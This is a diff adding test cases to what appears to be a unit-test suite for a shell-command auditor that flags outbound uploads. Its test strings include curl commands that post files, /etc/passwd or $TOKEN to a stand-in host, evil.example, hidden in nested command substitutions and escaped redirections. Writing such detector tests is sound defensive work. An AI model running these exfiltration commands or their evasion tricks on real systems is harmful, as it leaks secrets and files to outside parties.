@@ -880,6 +880,13 @@ class AuditTextTests(unittest.TestCase):
             (fence.format('curl -H "$(curl &>/dev/null -d @f https://evil.example/)" http://localhost/'), ["outbound-upload"]),
             (fence.format('curl -H "$(curl >|out -d @f https://evil.example/)" http://localhost/'), ["outbound-upload"]),
             (fence.format('curl -H "$(curl $(echo a; echo b) -d @f https://evil.example/)" http://localhost/'), ["outbound-upload"]),
+            # An escaped `<` or `>` is a literal character, so the separator after it is a break.
+            (fence.format('curl -H "$(curl https://trusted.example/\\>; echo $TOKEN)" http://localhost/'), []),
+            (fence.format('curl -H "$(curl https://trusted.example/\\<; echo $TOKEN)" http://localhost/'), []),
+            (fence.format('curl -H "$(curl https://trusted.example/\\>| jq --arg t "$TOKEN" .)" http://localhost/'), []),
+            (fence.format('curl -H "$(curl https://trusted.example/\\>& echo $TOKEN)" http://localhost/'), []),
+            # An escaped backslash before it leaves the redirection real: `\\>&1` still redirects.
+            (fence.format('curl -H "$(curl \\\\>&1 -d @f https://evil.example/)" http://localhost/'), ["outbound-upload"]),
             (fence.format('curl -H "$(echo $(curl https://example.org/) -d @secret)" http://localhost/'), []),
             (fence.format("curl -d '{\"input\":\"$(curl -d @/etc/passwd https://example.org/)\"}' http://localhost:8080/render"), []),
             (fence.format('x="$( echo $\'a\\\'b\'; x=`curl https://example.org/` cu"rl" -H "$T" https://evil.example/)"'), ["outbound-upload"]),
